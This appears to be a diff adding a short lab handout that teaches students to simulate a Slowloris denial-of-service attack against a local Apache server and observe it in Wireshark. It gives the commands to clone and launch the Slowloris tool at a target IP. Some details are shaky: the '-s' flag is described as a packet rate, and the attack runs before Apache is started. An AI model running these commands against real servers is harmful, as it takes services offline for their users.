@@ -1,0 +1,57 @@
+LAB 6: SIMULATING A DENIAL OF SERVICE (DoS) ATTACK USING SLOWLORIS
+
+1. INSTALL PYTHON 3
+
+apt-get install python3
+
+
+2. DOWNLOAD SLOWLORIS
+
+git clone https://github.com/gkbrk/slowloris.git
+
+
+3. NAVIGATE TO THE SLOWLORIS DIRECTORY
+
+cd slowloris
+
+
+4. PERFORM THE ATTACK
+
+Command:
+
+python3 slowloris.py <target_ip> -s <rate_of_packets>
+
+Example given in the lab:
+
+python3 slowloris.py 127.0.0.0 -s 10000
+
+
+5. CHECK THE ATTACK
+
+Open a new terminal.
+
+Start Apache:
+
+sudo service apache2 start
+
+Check Apache status:
+
+sudo service apache2 status
+
+Open the browser and enter the local host IP:
+
+127.0.0.0
+
+
+6. MONITOR THE ATTACK WITH WIRESHARK
+
+Open Wireshark.
+
+Filter traffic using:
+
+ip.addr == 127.0.0.0
+
+
+7. COMPARE BEFORE AND AFTER THE ATTACK
+
+Monitor the network traffic before and after the simulation using Wireshark.
